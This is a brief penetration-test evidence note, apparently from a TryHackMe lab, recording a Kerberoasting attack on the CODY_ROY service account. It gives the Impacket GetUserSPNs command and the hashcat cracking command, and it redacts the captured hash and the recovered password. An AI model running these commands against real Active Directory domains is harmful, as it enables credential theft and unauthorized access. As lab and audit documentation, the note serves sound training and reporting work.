@@ -1,0 +1,17 @@
+[Sanitized Evidence] Kerberoasting - CODY_ROY
+
+Commands:
+GetUserSPNs.py thm.local/Guest: -dc-ip 10.49.161.11 -outputfile kerberoast.txt
+
+hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt
+
+Result:
+A Kerberos service ticket for CODY_ROY was captured and successfully cracked offline,
+demonstrating a weak service-account password.
+
+Recovered password:
+[REDACTED]
+
+Sensitive material removed:
+- Kerberos TGS hash
+- Recovered plaintext password
